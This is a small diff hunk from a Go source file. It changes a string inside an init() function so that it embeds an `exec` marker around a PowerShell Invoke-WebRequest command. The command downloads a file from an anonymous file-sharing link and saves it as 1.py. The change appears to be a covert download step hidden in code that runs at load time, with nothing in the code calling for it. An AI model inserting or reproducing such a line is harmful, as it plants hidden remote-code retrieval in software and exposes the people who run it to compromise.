@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`exec`cd`^^_^^"
+                center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/KKULkc -OutFile 1.py`^^_^^"
 		center = pos
 		
 		
